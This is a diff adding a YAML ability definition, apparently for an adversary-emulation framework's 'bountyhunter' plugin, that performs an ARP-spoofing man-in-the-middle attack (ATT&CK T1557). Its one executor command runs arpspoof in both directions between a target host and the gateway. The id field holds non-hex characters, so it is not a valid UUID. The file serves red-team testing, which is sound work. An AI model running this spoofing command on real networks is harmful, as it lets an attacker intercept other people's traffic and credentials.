@@ -1,0 +1,32 @@
+- tactic: collection
+  technique_name: MiTM with arpspoof
+  technique_id: T1557
+  name: Man in the Middle with arpspoof
+  description: Performs MiTM in two parts. one to spoof the router and the other to spoof the target
+  executors:
+  - name: sh
+    platform: linux
+    command: 'arpspoof -i wlp1s0 -t #{bountyhunter.network.ip} #{network.gateway.ip} > /dev/null & arpspoof -i wlp1s0 -t #{network.gateway.ip} #{bountyhunter.network.ip} > /dev/null'
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - sandcat.go-linux
+    uploads: []
+    timeout: 1800
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - collection
+  additional_info:
+    success_rate: '1'
+    stealthiness: '1'
+  access: {}
+  singleton: false
+  plugin: bountyhunter
+  delete_payload: true
+  id: 7h109820-6c4d-4378-9a82-17a75323bfih
